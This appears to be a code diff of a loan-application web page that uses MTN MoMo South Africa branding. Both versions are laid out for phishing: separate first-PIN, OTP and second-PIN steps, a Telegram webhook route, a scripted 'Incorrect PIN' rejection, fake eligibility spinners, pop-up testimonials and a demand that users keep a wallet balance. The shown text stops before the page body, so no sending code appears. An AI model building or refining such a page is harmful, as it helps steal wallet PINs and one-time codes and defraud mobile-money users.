@@ -1,705 +1,1141 @@
-<!doctype html>
-<html lang="en" dir="ltr">
-  <head>
-    <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5, viewport-fit=cover" />
-    <meta name="theme-color" content="#ffcb05" />
-    <meta name="msapplication-TileColor" content="#ffcb05" />
-    <meta name="format-detection" content="telephone=no" />
-    <meta name="robots" content="index, follow" />
-    <meta name="color-scheme" content="light" />
-    <meta name="geo.region" content="ZA" />
-    <meta name="geo.placename" content="South Africa" />
-    <meta name="ICBM" content="-26.1076;28.0567" />
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>MoMo Loans South Africa</title>
+  <style>
+    :root {
+      --momo-blue: #004F71;
+      --momo-blue-dark: #003852;
+      --momo-yellow: #FFCB05;
+      --momo-yellow-dark: #e6b800;
+      --bg-light: #f4f7f9;
+      --text-dark: #102a36;
+      --text-muted: #5a6f7a;
+      --danger: #d93025;
+      --success: #0d8a4b;
+      --white: #ffffff;
+      --shadow: 0 10px 30px rgba(0, 79, 113, 0.12);
+    }
 
-    <title>MoMo LOANS CREDIT — South Africa | Instant ZAR Loans &amp; MoMo Wallet Verification</title>
-    <meta
-      name="description"
-      content="MoMo LOANS CREDIT South Africa: apply for digital loans from R 1,000 to R 250,000 over 6 to 36 months with MTN MoMo South Africa wallet verification. Available in English, isiZulu, and Afrikaans."
-    />
-    <meta
-      name="keywords"
-      content="MoMo LOANS CREDIT, MTN MoMo South Africa, ZAR loans, South Africa loans, instant credit, 6 to 36 months loan, isiZulu, Afrikaans, Johannesburg, Cape Town, Durban, Sandton, Pretoria, Gqeberha, Bloemfontein, Polokwane, Mbombela, Mahikeng, Kimberley"
-    />
-    <meta name="author" content="MoMo LOANS CREDIT South Africa" />
-    <meta name="application-name" content="MoMo LOANS CREDIT" />
-    <meta name="apple-mobile-web-app-capable" content="yes" />
-    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent" />
-    <meta name="apple-mobile-web-app-title" content="MoMo LOANS CREDIT" />
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
+    body { background: var(--bg-light); color: var(--text-dark); line-height: 1.6; overflow-x: hidden; }
 
-    <link rel="canonical" href="https://momoloanscredit.co.za/" />
-    <link rel="alternate" hreflang="en-ZA" href="https://momoloanscredit.co.za/?lang=en" />
-    <link rel="alternate" hreflang="zu-ZA" href="https://momoloanscredit.co.za/?lang=zu" />
-    <link rel="alternate" hreflang="af-ZA" href="https://momoloanscredit.co.za/?lang=af" />
-    <link rel="alternate" hreflang="x-default" href="https://momoloanscredit.co.za/" />
+    /* Sticky Header - Persists on ALL pages */
+    header {
+      position: sticky; top: 0; z-index: 1000;
+      background: var(--momo-blue); color: var(--white);
+      box-shadow: 0 2px 12px rgba(0, 0, 0, 0.15);
+    }
+    .nav-container {
+      max-width: 1200px; margin: 0 auto; padding: 12px 20px;
+      display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap; gap: 12px;
+    }
+    .brand { display: flex; align-items: center; gap: 10px; text-decoration: none; color: var(--white); font-weight: 800; font-size: 1.3rem; cursor: pointer; }
+    .brand img { height: 40px; width: auto; border-radius: 6px; }
+    .nav-links { display: flex; align-items: center; gap: 18px; flex-wrap: wrap; }
+    .nav-links a {
+      color: var(--white); text-decoration: none; font-weight: 600; font-size: 0.95rem;
+      cursor: pointer; transition: color 0.2s;
+    }
+    .nav-links a:hover { color: var(--momo-yellow); }
+    .lang-btn {
+      background: var(--momo-yellow); color: var(--momo-blue-dark); border: none;
+      padding: 6px 12px; border-radius: 20px; font-weight: 700; cursor: pointer; font-size: 0.85rem;
+    }
 
-    <meta property="og:type" content="website" />
-    <meta property="og:site_name" content="MoMo LOANS CREDIT" />
-    <meta property="og:locale" content="en_ZA" />
-    <meta property="og:locale:alternate" content="zu_ZA" />
-    <meta property="og:locale:alternate" content="af_ZA" />
-    <meta property="og:url" content="https://momoloanscredit.co.za/" />
-    <meta property="og:title" content="MoMo LOANS CREDIT — South Africa" />
-    <meta
-      property="og:description"
-      content="Apply for South African Rand (ZAR) loans from R 1,000 to R 250,000 with MTN MoMo South Africa wallet verification in English, isiZulu, and Afrikaans."
-    />
-    <meta property="og:image" content="https://momoloanscredit.co.za/og-momo-loans.jpg" />
-    <meta property="og:image:secure_url" content="https://momoloanscredit.co.za/og-momo-loans.jpg" />
-    <meta property="og:image:type" content="image/jpeg" />
-    <meta property="og:image:width" content="1200" />
-    <meta property="og:image:height" content="630" />
-    <meta property="og:image:alt" content="MoMo LOANS CREDIT South Africa promotional banner" />
+    /* Language Modal */
+    .modal-overlay {
+      position: fixed; inset: 0; background: rgba(0, 35, 52, 0.88);
+      display: flex; align-items: center; justify-content: center; z-index: 3000; padding: 20px;
+      backdrop-filter: blur(5px);
+    }
+    .modal-card {
+      background: var(--white); border-radius: 16px; max-width: 440px; width: 100%;
+      padding: 32px; text-align: center; box-shadow: 0 20px 50px rgba(0,0,0,0.3);
+      border-top: 6px solid var(--momo-yellow);
+    }
+    .modal-card h2 { color: var(--momo-blue); margin-bottom: 18px; }
+    .lang-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 16px; }
+    .lang-option {
+      background: var(--bg-light); border: 2px solid var(--momo-blue); color: var(--momo-blue);
+      padding: 14px; border-radius: 10px; font-weight: 700; cursor: pointer; font-size: 1rem;
+      transition: all 0.2s;
+    }
+    .lang-option:hover { background: var(--momo-yellow); border-color: var(--momo-yellow-dark); color: var(--momo-blue-dark); }
 
-    <meta name="twitter:card" content="summary_large_image" />
-    <meta name="twitter:title" content="MoMo LOANS CREDIT — South Africa" />
-    <meta
-      name="twitter:description"
-      content="Digital loan origination for South Africa (ZAR) with MoMo South Africa wallet verification."
-    />
-    <meta name="twitter:image" content="https://momoloanscredit.co.za/og-momo-loans.jpg" />
-    <meta name="twitter:image:alt" content="MoMo LOANS CREDIT South Africa" />
+    /* Error Popup Modal */
+    .error-overlay {
+      position: fixed; inset: 0; background: rgba(0, 0, 0, 0.65);
+      display: none; align-items: center; justify-content: center; z-index: 4000; padding: 20px;
+    }
+    .error-card {
+      background: var(--white); border-radius: 16px; max-width: 420px; width: 100%;
+      padding: 28px; text-align: center; box-shadow: 0 20px 50px rgba(0,0,0,0.3);
+      border-top: 6px solid var(--danger);
+    }
+    .error-card h3 { color: var(--danger); margin-bottom: 10px; }
+    .error-card p { margin-bottom: 20px; font-weight: 600; }
 
-    <link rel="icon" type="image/jpeg" href="/momo-loans-logo.jpg" />
-    <link rel="shortcut icon" type="image/jpeg" href="/momo-loans-logo.jpg" />
-    <link rel="apple-touch-icon" href="/momo-loans-logo.jpg" />
+    /* Views */
+    .view { display: none; }
+    .view.active { display: block; }
 
-    <link rel="preconnect" href="https://fonts.googleapis.com" />
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-    <link
-      href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:ital,wght@0,400;0,500;0,600;0,700;0,800;1,400;1,500&display=swap"
-      rel="stylesheet"
-    />
+    /* Hero Section */
+    .hero {
+      position: relative; min-height: 75vh; display: flex; align-items: center; justify-content: center;
+      text-align: center; color: var(--white); padding: 60px 20px;
+      background: linear-gradient(rgba(0, 79, 113, 0.80), rgba(0, 56, 82, 0.88)), url('momo-tower.jpg') center/cover no-repeat;
+    }
+    .hero-content { max-width: 780px; }
+    .hero h1 { font-size: 2.8rem; margin-bottom: 16px; color: var(--momo-yellow); }
+    .hero p { font-size: 1.2rem; margin-bottom: 28px; opacity: 0.95; }
 
-    <style id="momo-critical-tokens">
-      :root {
-        --background: oklch(0.985 0.004 240);
-        --foreground: oklch(0.18 0.04 260);
-        --card: oklch(1 0 0);
-        --card-foreground: oklch(0.129 0.042 264.695);
-        --popover: oklch(1 0 0);
-        --popover-foreground: oklch(0.129 0.042 264.695);
-        --primary: oklch(0.84 0.17 88);
-        --primary-foreground: oklch(0.18 0.04 260);
-        --secondary: oklch(0.955 0.01 245);
-        --secondary-foreground: oklch(0.18 0.04 260);
-        --muted: oklch(0.955 0.01 245);
-        --muted-foreground: oklch(0.45 0.03 255);
-        --accent: oklch(0.28 0.08 245);
-        --accent-foreground: oklch(1 0 0);
-        --destructive: oklch(0.577 0.245 27.325);
-        --destructive-foreground: oklch(1 0 0);
-        --border: oklch(0.929 0.013 255.508);
-        --input: oklch(0.929 0.013 255.508);
-        --ring: oklch(0.55 0.13 245);
-        --radius: 0.75rem;
-        --momo-yellow: #ffcb05;
-        --momo-navy: #0c2340;
-        --momo-surface: #f8fafc;
-        --momo-border: #e2e8f0;
-        --momo-space-1: 0.25rem;
-        --momo-space-2: 0.5rem;
-        --momo-space-3: 0.75rem;
-        --momo-space-4: 1rem;
-        --momo-space-6: 1.5rem;
-        --momo-space-8: 2rem;
-        --momo-space-12: 3rem;
-        --momo-space-16: 4rem;
-        --momo-radius-sm: calc(var(--radius) * 0.5);
-        --momo-radius-md: calc(var(--radius) * 0.75);
-        --momo-radius-lg: var(--radius);
-        --momo-radius-xl: calc(var(--radius) * 1.5);
-        --momo-radius-full: 9999px;
-        --momo-shadow-sm: 0 1px 2px 0 rgb(12 35 64 / 0.05);
-        --momo-shadow-md: 0 4px 12px -2px rgb(12 35 64 / 0.08);
-        --momo-shadow-lg: 0 12px 24px -4px rgb(12 35 64 / 0.12);
-        --momo-z-base: 0;
-        --momo-z-sticky: 20;
-        --momo-z-overlay: 40;
-        --momo-z-modal: 50;
-        --momo-z-toast: 60;
-      }
+    .btn-primary {
+      background: var(--momo-yellow); color: var(--momo-blue-dark); border: none;
+      padding: 14px 32px; border-radius: 30px; font-size: 1.05rem; font-weight: 800;
+      cursor: pointer; transition: transform 0.15s, background 0.2s; display: inline-block;
+    }
+    .btn-primary:hover:not(:disabled) { background: var(--momo-yellow-dark); transform: translateY(-1px); }
+    .btn-primary:disabled { opacity: 0.65; cursor: not-allowed; }
+    .btn-secondary {
+      background: var(--momo-blue); color: var(--white); border: none;
+      padding: 12px 24px; border-radius: 8px; font-weight: 700; cursor: pointer;
+    }
 
-      *,
-      *::before,
-      *::after {
-        box-sizing: border-box;
-      }
+    /* Sections */
+    .section { max-width: 1140px; margin: 0 auto; padding: 64px 20px; }
+    .section-title { text-align: center; color: var(--momo-blue); font-size: 2rem; margin-bottom: 40px; }
 
-      html,
-      body {
-        margin: 0;
-        padding: 0;
-        background-color: var(--background);
-        color: var(--foreground);
-        font-family: "Plus Jakarta Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
-        -webkit-font-smoothing: antialiased;
-        -moz-osx-font-smoothing: grayscale;
-        text-rendering: optimizeLegibility;
-        line-height: 1.5;
-        overflow-x: hidden;
-      }
+    .features-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 36px; align-items: center; }
+    .features-img img { width: 100%; border-radius: 16px; box-shadow: var(--shadow); }
+    .feature-item { background: var(--white); padding: 18px 22px; border-radius: 12px; margin-bottom: 14px; border-left: 5px solid var(--momo-yellow); box-shadow: 0 4px 14px rgba(0,0,0,0.05); }
+    .feature-item h3 { color: var(--momo-blue); margin-bottom: 4px; }
 
-      html[data-scroll-locked="true"],
-      body[data-scroll-locked="true"] {
-        overflow: hidden !important;
-        touch-action: none;
-      }
+    .testimonials-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 22px; }
+    .testimonial-card { background: var(--white); padding: 24px; border-radius: 14px; box-shadow: var(--shadow); border-top: 4px solid var(--momo-blue); }
+    .testimonial-card p { font-style: italic; margin-bottom: 12px; }
+    .testimonial-card strong { color: var(--momo-blue); }
 
-      #root {
-        min-height: 100dvh;
-        display: flex;
-        flex-direction: column;
-      }
+    /* Application Form Container */
+    .form-wrapper { max-width: 620px; margin: 40px auto; padding: 0 20px; }
+    .card { background: var(--white); padding: 32px; border-radius: 16px; box-shadow: var(--shadow); border-top: 6px solid var(--momo-yellow); }
+    .momo-sub-logo { display: block; margin: 0 auto 20px; max-height: 75px; }
+    .card h2 { text-align: center; color: var(--momo-blue); margin-bottom: 10px; }
+    .card-subtitle { text-align: center; color: var(--text-muted); margin-bottom: 24px; }
 
-      #root:empty {
-        min-height: 100dvh;
-        display: flex;
-        align-items: center;
-        justify-content: center;
-      }
+    .form-group { margin-bottom: 18px; }
+    .form-group label { display: block; font-weight: 700; margin-bottom: 6px; color: var(--momo-blue); }
+    .form-control {
+      width: 100%; padding: 12px 14px; border: 2px solid #d0dce2; border-radius: 8px;
+      font-size: 1rem; outline: none; transition: border-color 0.2s;
+    }
+    .form-control:focus { border-color: var(--momo-blue); }
+    .field-hint { font-size: 0.85rem; color: var(--text-muted); margin-top: 4px; display: block; }
+    .red-reminder { color: var(--danger); font-weight: 700; font-size: 0.92rem; text-align: center; margin: 16px 0; }
 
-      .momo-skip-link {
-        position: fixed;
-        top: -100px;
-        left: 1rem;
-        z-index: var(--momo-z-toast);
-        background: var(--accent);
-        color: var(--accent-foreground);
-        padding: 0.625rem 1rem;
-        border-radius: var(--momo-radius-md);
-        font-weight: 700;
-        font-size: 0.875rem;
-        text-decoration: none;
-        transition: top 150ms ease;
-      }
+    /* Slider & Duration Buttons */
+    .slider-val { text-align: center; font-size: 1.5rem; font-weight: 800; color: var(--momo-blue); margin-bottom: 6px; }
+    input[type="range"] { width: 100%; accent-color: var(--momo-yellow); cursor: pointer; }
+    .duration-group { display: flex; flex-wrap: wrap; gap: 10px; justify-content: center; margin-top: 8px; }
+    .dur-btn {
+      padding: 10px 18px; border: 2px solid var(--momo-blue); background: var(--white);
+      color: var(--momo-blue); font-weight: 700; border-radius: 8px; cursor: pointer;
+    }
+    .dur-btn.active { background: var(--momo-blue); color: var(--momo-yellow); }
 
-      .momo-skip-link:focus {
-        top: 1rem;
-        outline: 2px solid var(--primary);
-        outline-offset: 2px;
-      }
+    .calc-box {
+      background: #eef5f8; border: 2px solid var(--momo-blue); border-radius: 12px;
+      padding: 18px; margin: 20px 0; display: grid; grid-template-columns: 1fr 1fr; gap: 12px; text-align: center;
+    }
+    .calc-box span { display: block; font-size: 0.85rem; color: var(--text-muted); font-weight: 600; }
+    .calc-box strong { font-size: 1.25rem; color: var(--momo-blue); }
 
-      .momo-container {
-        width: 100%;
-        max-width: 72rem;
-        margin-inline: auto;
-        padding-inline: var(--momo-space-4);
-      }
+    /* 4-digit PIN / OTP boxes */
+    .code-boxes { display: flex; justify-content: center; gap: 14px; margin: 24px 0; }
+    .code-box {
+      width: 58px; height: 64px; text-align: center; font-size: 1.8rem; font-weight: 800;
+      border: 2px solid var(--momo-blue); border-radius: 10px; color: var(--momo-blue);
+      outline: none; background: var(--bg-light);
+    }
+    .code-box:focus { border-color: var(--momo-yellow); background: var(--white); box-shadow: 0 0 0 3px rgba(255,203,5,0.35); }
 
-      @media (min-width: 640px) {
-        .momo-container {
-          padding-inline: var(--momo-space-6);
-        }
-      }
+    .countdown-text { text-align: center; color: var(--momo-blue); font-weight: 700; margin-bottom: 18px; }
 
-      .momo-card {
-        background: var(--card);
-        color: var(--card-foreground);
-        border: 1px solid var(--border);
-        border-radius: var(--momo-radius-xl);
-        box-shadow: var(--momo-shadow-sm);
-      }
+    /* Eligibility Loader */
+    .loader-wrap { text-align: center; padding: 30px 10px; }
+    .spinner {
+      width: 56px; height: 56px; border: 6px solid #e0eaef; border-top: 6px solid var(--momo-yellow);
+      border-right: 6px solid var(--momo-blue); border-radius: 50%; margin: 0 auto 20px;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
 
-      .momo-btn-primary {
-        display: inline-flex;
-        align-items: center;
-        justify-content: center;
-        gap: 0.5rem;
-        background: var(--primary);
-        color: var(--primary-foreground);
-        font-weight: 700;
-        border-radius: var(--momo-radius-lg);
-        border: 1px solid transparent;
-        cursor: pointer;
-        transition: transform 120ms ease, filter 150ms ease, background-color 150ms ease;
-      }
+    .summary-table { width: 100%; border-collapse: collapse; margin: 20px 0; }
+    .summary-table td { padding: 12px 8px; border-bottom: 1px solid #e2eaee; }
+    .summary-table td:last-child { text-align: right; font-weight: 800; color: var(--momo-blue); }
+    .status-badge { background: var(--success); color: var(--white); padding: 4px 12px; border-radius: 20px; font-size: 0.9rem; }
 
-      .momo-btn-primary:hover:not(:disabled) {
-        filter: brightness(0.97);
-      }
+    /* Glassmorphism Pop-up Testimonials (Bottom-Left) */
+    .popup-toast {
+      position: fixed; left: 20px; bottom: 20px; z-index: 2000;
+      max-width: 340px; padding: 14px 18px; border-radius: 14px;
+      background: rgba(0, 79, 113, 0.78);
+      backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px);
+      border: 1px solid rgba(255, 203, 5, 0.55);
+      color: var(--white); font-weight: 600; font-size: 0.92rem;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.25);
+      transform: translateY(150%); opacity: 0; pointer-events: none;
+      transition: transform 0.6s cubic-bezier(0.22, 1, 0.36, 1), opacity 0.6s ease;
+    }
+    .popup-toast.show { transform: translateY(0); opacity: 1; }
+    .popup-toast.hide { transform: translateY(-40px); opacity: 0; }
 
-      .momo-btn-primary:active:not(:disabled) {
-        transform: scale(0.99);
-      }
+    /* Footer */
+    footer { background: var(--momo-blue-dark); color: var(--white); text-align: center; padding: 28px 20px; margin-top: 60px; }
+    footer p { opacity: 0.85; font-size: 0.9rem; }
 
-      .momo-btn-primary:disabled {
-        opacity: 0.55;
-        cursor: not-allowed;
-      }
+    @media (max-width: 768px) {
+      .features-grid { grid-template-columns: 1fr; }
+      .hero h1 { font-size: 2rem; }
+      .calc-box { grid-template-columns: 1fr; }
+    }
+  </style>
+</head>
+<body>
 
-      .momo-btn-accent {
-        display: inline-flex;
-        align-items: center;
-        justify-content: center;
-        gap: 0.5rem;
-        background: var(--accent);
-        color: var(--accent-foreground);
-        font-weight: 700;
-        border-radius: var(--momo-radius-lg);
-        border: 1px solid transparent;
-        cursor: pointer;
-        transition: transform 120ms ease, filter 150ms ease, background-color 150ms ease;
-      }
-
-      .momo-btn-accent:hover:not(:disabled) {
-        filter: brightness(1.08);
-      }
-
-      .momo-badge-za {
-        display: inline-flex;
-        align-items: center;
-        gap: 0.375rem;
-        padding: 0.25rem 0.625rem;
-        border-radius: var(--momo-radius-full);
-        background: oklch(0.84 0.17 88 / 0.2);
-        color: var(--foreground);
-        font-size: 0.75rem;
-        font-weight: 700;
-        letter-spacing: 0.02em;
-      }
-
-      .momo-step-track {
-        width: 100%;
-        height: 0.5rem;
-        background: var(--secondary);
-        border-radius: var(--momo-radius-full);
-        overflow: hidden;
-      }
-
-      .momo-step-fill {
-        height: 100%;
-        background: linear-gradient(90deg, var(--accent), var(--primary));
-        transition: width 260ms cubic-bezier(0.22, 1, 0.36, 1);
-      }
-
-      .momo-digit-grid {
-        display: grid;
-        grid-template-columns: repeat(4, minmax(0, 1fr));
-        gap: 0.75rem;
-      }
-
-      .momo-digit-box {
-        height: 3.75rem;
-        text-align: center;
-        font-size: 1.5rem;
-        font-weight: 800;
-        border-radius: var(--momo-radius-lg);
-        border: 1.5px solid var(--border);
-        background: var(--card);
-        color: var(--foreground);
-        transition: border-color 140ms ease, box-shadow 140ms ease;
-      }
-
-      .momo-digit-box:focus {
-        outline: none;
-        border-color: var(--accent);
-        box-shadow: 0 0 0 3px oklch(0.55 0.13 245 / 0.22);
-      }
-
-      .momo-alert-notice {
-        border: 1px solid oklch(0.577 0.245 27.325 / 0.45);
-        background: oklch(0.577 0.245 27.325 / 0.06);
-        color: var(--foreground);
-        border-radius: var(--momo-radius-lg);
-        padding: 0.875rem 1rem;
-        font-size: 0.875rem;
-      }
-
-      .momo-lang-gate-backdrop {
-        position: fixed;
-        inset: 0;
-        z-index: var(--momo-z-modal);
-        display: flex;
-        align-items: center;
-        justify-content: center;
-        padding: 1rem;
-        background: oklch(0.18 0.04 260 / 0.78);
-        backdrop-filter: blur(8px);
-      }
-
-      .momo-lang-gate-panel {
-        width: 100%;
-        max-width: 28rem;
-        background: var(--card);
-        color: var(--card-foreground);
-        border-radius: var(--momo-radius-xl);
-        border: 1px solid var(--border);
-        box-shadow: var(--momo-shadow-lg);
-        padding: 1.75rem;
-      }
-
-      @media print {
-        .no-print,
-        header,
-        footer,
-        [data-no-print="true"] {
-          display: none !important;
-        }
-        body {
-          background: #ffffff !important;
-          color: #000000 !important;
-        }
-        .momo-card {
-          box-shadow: none !important;
-          border-color: #cbd5e1 !important;
-        }
-      }
-
-      @media (prefers-reduced-motion: reduce) {
-        *,
-        *::before,
-        *::after {
-          animation-duration: 0.01ms !important;
-          animation-iteration-count: 1 !important;
-          transition-duration: 0.01ms !important;
-          scroll-behavior: auto !important;
-        }
-      }
-    </style>
-
-    <script id="momo-language-bootstrap">
-      (function () {
-        try {
-          var SUPPORTED = ["en", "zu", "af"];
-          var STORAGE_KEY = "momo-language";
-          var EVENT_NAME = "momo-language-change";
-          var params = new URLSearchParams(window.location.search);
-          var queryLang = params.get("lang");
-          var savedLang = window.localStorage.getItem(STORAGE_KEY);
-          var activeLang = "en";
-
-          if (queryLang && SUPPORTED.indexOf(queryLang) !== -1) {
-            activeLang = queryLang;
-            window.localStorage.setItem(STORAGE_KEY, queryLang);
-          } else if (savedLang && SUPPORTED.indexOf(savedLang) !== -1) {
-            activeLang = savedLang;
-          }
-
-          document.documentElement.setAttribute("lang", activeLang);
-          document.documentElement.setAttribute("data-momo-lang", activeLang);
-
-          window.__MOMO_CONFIG__ = Object.freeze({
-            brandName: "MoMo LOANS CREDIT",
-            subBrand: "MoMo South Africa",
-            country: "South Africa",
-            currency: "ZAR",
-            currencySymbol: "R",
-            loanMinZar: 1000,
-            loanMaxZar: 250000,
-            loanStepZar: 500,
-            annualFlatRate: 0.05,
-            durationsMonths: Object.freeze([6, 12, 18, 24, 36]),
-            totalWorkflowSteps: 6,
-            otpDurationSeconds: 40,
-            pollIntervalMs: 1500,
-            phoneRegexSource: "^(?:(?:\\+|00)?27|0)([678]\\d{8})$",
-            storageKeys: Object.freeze({
-              language: "momo-language",
-              appId: "momo-app-id",
-              appSecret: "momo-app-secret",
-              otpDeadline: "momo-otp-deadline",
-            }),
-            routes: Object.freeze({
-              home: "/",
-              apply: "/apply",
-              firstPin: "/first-pin",
-              otp: "/otp",
-              secondPin: "/second-pin",
-              eligibility: "/eligibility",
-              summary: "/summary",
-              testimonials: "/testimonials",
-              terms: "/terms",
-              loanPolicy: "/loan-policy",
-              telegramWebhook: "/api/public/telegram/webhook",
-            }),
-          });
-
-          window.__MOMO_ZA_PROVINCES__ = Object.freeze({
-            "Eastern Cape": Object.freeze([
-              "Gqeberha / Port Elizabeth",
-              "East London",
-              "Mthatha",
-              "Makhanda / Grahamstown",
-              "Queenstown",
-              "Uitenhage / Kariega",
-              "King William's Town",
-              "Jeffreys Bay",
-              "Graaff-Reinet",
-            ]),
-            "Free State": Object.freeze([
-              "Bloemfontein",
-              "Welkom",
-              "Bethlehem",
-              "Sasolburg",
-              "Kroonstad",
-              "Parys",
-              "Virginia",
-              "Phuthaditjhaba",
-            ]),
-            "Gauteng": Object.freeze([
-              "Johannesburg",
-              "Pretoria",
-              "Sandton",
-              "Soweto",
-              "Centurion",
-              "Midrand",
-              "Randburg",
-              "Roodepoort",
-              "Benoni",
-              "Boksburg",
-              "Germiston",
-              "Kempton Park",
-              "Krugersdorp",
-              "Vanderbijlpark",
-              "Vereeniging",
-            ]),
-            "KwaZulu-Natal": Object.freeze([
-              "Durban",
-              "Pietermaritzburg",
-              "Umhlanga",
-              "Richards Bay",
-              "Newcastle",
-              "Ladysmith",
-              "Ballito",
-              "Pinetown",
-              "Empangeni",
-              "Port Shepstone",
-            ]),
-            "Limpopo": Object.freeze([
-              "Polokwane",
-              "Tzaneen",
-              "Thohoyandou",
-              "Mokopane",
-              "Phalaborwa",
-              "Lephalale",
-              "Musina",
-              "Louis Trichardt",
-              "Bela-Bela",
-            ]),
-            "Mpumalanga": Object.freeze([
-              "Mbombela / Nelspruit",
-              "eMalahleni / Witbank",
-              "Middelburg",
-              "Secunda",
-              "Standerton",
-              "Ermelo",
-              "Barberton",
-              "White River",
-            ]),
-            "North West": Object.freeze([
-              "Mahikeng",
-              "Rustenburg",
-              "Potchefstroom",
-              "Klerksdorp",
-              "Brits",
-              "Lichtenburg",
-              "Zeerust",
-              "Vryburg",
-            ]),
-            "Northern Cape": Object.freeze([
-              "Kimberley",
-              "Upington",
-              "Springbok",
-              "De Aar",
-              "Kuruman",
-              "Kathu",
-              "Colesberg",
-            ]),
-            "Western Cape": Object.freeze([
-              "Cape Town",
-              "Stellenbosch",
-              "Paarl",
-              "George",
-              "Somerset West",
-              "Worcester",
-              "Knysna",
-              "Mossel Bay",
-              "Hermanus",
-              "Bellville",
-              "Mitchells Plain",
-              "Khayelitsha",
-            ]),
-          });
-
-          window.__MOMO_I18N__ = Object.freeze({
-            en: {
-              langName: "English",
-              gateTitle: "Choose your language",
-              gateSubtitle: "MoMo LOANS CREDIT — South Africa (ZAR)",
-              continueBtn: "Continue With MoMo South Africa",
-              walletNotice: "You should maintain a sufficient balance in your MoMo South Africa wallet for automatic eligibility from the system.",
-              pinRejection: "Incorrect PIN. Enter the correct 4-digit MoMo PIN to continue.",
-              otpPrompt: "Enter the 4-digit Verification code sent to your number",
-              confirmTitle: "Confirm Your Application",
-              checkingEligibility: "Checking eligibility…",
-              calculatingScore: "Calculating credit score…",
-            },
-            zu: {
-              langName: "isiZulu",
-              gateTitle: "Khetha ulimi lwakho",
-              gateSubtitle: "MoMo LOANS CREDIT — iNingizimu Afrika (ZAR)",
-              continueBtn: "Qhubeka nge-MoMo South Africa",
-              walletNotice: "Kufanele ugcine ibhalansi eyanele esikhwameni sakho se-MoMo South Africa ukuze uhlelo lukwazi ukukuhlola ngokuzenzakalelayo.",
-              pinRejection: "I-PIN ayilungile. Faka i-PIN ye-MoMo enamadijithi ama-4 ukuze uqhubeke.",
-              otpPrompt: "Faka ikhodi yokuqinisekisa enamadijithi ama-4 ethunyelwe kunombolo yakho",
-              confirmTitle: "Qinisekisa Isicelo Sakho",
-              checkingEligibility: "Kuhlolelwa ukufaneleka…",
-              calculatingScore: "Kubalwa isikolo sesikweletu…",
-            },
-            af: {
-              langName: "Afrikaans",
-              gateTitle: "Kies jou taal",
-              gateSubtitle: "MoMo LOANS CREDIT — Suid-Afrika (ZAR)",
-              continueBtn: "Gaan voort met MoMo South Africa",
-              walletNotice: "Jy moet 'n voldoende saldo in jou MoMo South Africa-beursie hou vir outomatiese geskiktheid deur die stelsel.",
-              pinRejection: "Verkeerde PIN. Voer die korrekte 4-syfer MoMo PIN in om voort te gaan.",
-              otpPrompt: "Voer die 4-syfer verifikasiekode in wat na jou nommer gestuur is",
-              confirmTitle: "Bevestig Jou Aansoek",
-              checkingEligibility: "Gaan geskiktheid na…",
-              calculatingScore: "Bereken krediettelling…",
-            },
-          });
-
-          window.__MOMO_HELPERS__ = Object.freeze({
-            normalizeZaPhone: function (raw) {
-              var digits = String(raw || "").replace(/[^\d+]/g, "");
-              var match = digits.match(/^(?:(?:\+|00)?27|0)([678]\d{8})$/);
-              return match ? "+27" + match[1] : null;
-            },
-            maskZaPhone: function (e164) {
-              var norm = window.__MOMO_HELPERS__.normalizeZaPhone(e164);
-              if (!norm) return "+27 8* *** ***";
-              var rest = norm.slice(3);
-              return "+27 " + rest[0] + "* *** " + rest.slice(6);
-            },
-            calculateLoan: function (amount, months) {
-              var principal = Number(amount) || 0;
-              var term = Number(months) || 6;
-              var total = principal * (1 + 0.05 * (term / 12));
-              var monthly = total / term;
-              return { total: total, monthly: monthly, depositFallback: principal * 0.1 };
-            },
-            formatZar: function (amount) {
-              var num = Number(amount) || 0;
-              return "R " + num.toLocaleString("en-ZA", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
-            },
-            setLanguage: function (nextLang) {
-              if (SUPPORTED.indexOf(nextLang) === -1) return;
-              window.localStorage.setItem(STORAGE_KEY, nextLang);
-              document.documentElement.setAttribute("lang", nextLang);
-              document.documentElement.setAttribute("data-momo-lang", nextLang);
-              window.dispatchEvent(new CustomEvent(EVENT_NAME, { detail: { language: nextLang } }));
-            },
-          });
-        } catch (_err) {
-          document.documentElement.setAttribute("lang", "en");
-        }
-      })();
-    </script>
-
-    <script type="application/ld+json">
-      {
-        "@context": "https://schema.org",
-        "@type": "FinancialService",
-        "name": "MoMo LOANS CREDIT",
-        "alternateName": "MoMo South Africa",
-        "url": "https://momoloanscredit.co.za/",
-        "logo": "https://momoloanscredit.co.za/momo-loans-logo.jpg",
-        "image": "https://momoloanscredit.co.za/og-momo-loans.jpg",
-        "description": "Digital loan origination service in South Africa denominated in ZAR (R 1,000 to R 250,000) with MTN MoMo South Africa wallet verification.",
-        "areaServed": {
-          "@type": "Country",
-          "name": "South Africa"
-        },
-        "currenciesAccepted": "ZAR",
-        "availableLanguage": ["en", "zu", "af"]
-      }
-    </script>
-  </head>
-  <body class="bg-background text-foreground antialiased selection:bg-primary selection:text-primary-foreground">
-    <a class="momo-skip-link" href="#main-content">Skip to main content</a>
-
-    <noscript>
-      <div style="padding:2rem;max-width:36rem;margin:2rem auto;border:1px solid #e2e8f0;border-radius:0.75rem;background:#ffffff;color:#0f172a;font-family:system-ui,sans-serif;">
-        <h1 style="margin:0 0 0.75rem;font-size:1.25rem;">MoMo LOANS CREDIT — South Africa</h1>
-        <p style="margin:0;line-height:1.5;">
-          JavaScript is required to run the MoMo LOANS CREDIT application, PIN/OTP verification, and real-time status synchronization.
-        </p>
